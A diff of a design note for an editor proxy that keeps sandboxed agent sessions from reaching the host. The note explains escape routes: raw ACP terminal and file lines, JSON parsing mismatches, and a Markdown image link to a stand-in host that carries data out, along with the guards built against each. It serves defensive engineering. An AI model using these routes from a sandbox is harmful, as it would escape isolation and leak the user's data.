@@ -3,7 +3,7 @@ name: acp-editor-host-access
 description: no session's box can reach the host through the editor; filtered and offline also close images and links; what a box may still ask, and why lines are read strictly
 subsystem: acp
 sources: [internal/acpproxy/host_access.go, internal/acpproxy/image_guard.go, internal/acpproxy/markdown_images.go, internal/acpproxy/proxy.go, internal/cli/acp_cmd.go, internal/cli/fork_acp.go, internal/box/editor_box_wait_live_test.go]
-updated: 2026-12-05
+updated: 2026-12-18
 ---
 ACP's `fs/*` and `terminal/*` run on the editor's computer, outside the box, and a login button can run
 a command there. Any program in a box can write these straight onto the adapter's stdout: from inside a
@@ -31,7 +31,7 @@ work in a filtered or offline session.
 Traps:
 - **Box lines reach the editor whole in two places:** `pumpChild` and `answerInitialize`, and a new write of a
   box's line must go through `p.forEditor`. Replay's `process` drops requests. The other writes are `session/update`
-  lines Coop builds, with box text inside.
+  lines co:op builds, with box text inside.
 - **Read lines strictly.** Go's JSON folds key case and keeps the last duplicate, so the proxy's own `parse` can
   see `session/update` where an editor sees `terminal/create`. A carriage return is whitespace to JSON and a line
   end to Java's `readLine`. `readBoxLine` refuses all of these.
@@ -48,7 +48,7 @@ Dropped today with no effect in Zed: `_auth/status_update` (Claude) and `_x.ai/*
 **Images.** Zed loads an image in an agent's Markdown by itself (`resolve_agent_image` in its `agent_ui.rs`), so
 `![x](https://example.org/?data=...)` would carry data out with no click. It also looks a path up in the project and
 follows a symlink, so a box can point `![x](a.png)` at anything the host can open, such as a network mount. In a
-filtered session `p.out` is an `imageGuard` (`image_guard.go`), which reads every line for the editor, Coop's own
+filtered session `p.out` is an `imageGuard` (`image_guard.go`), which reads every line for the editor, co:op's own
 too, because they quote a box's words. Its `imageEscaper` (`markdown_images.go`) knows two rules and no block
 structure: `![text](address` gets `\!`, and a definition, `[label]: address`, gets `]\:`, so `![a]` and `![a][b]` have
 nothing to load. Only `![text](data:...)` may stay an image. Traps:
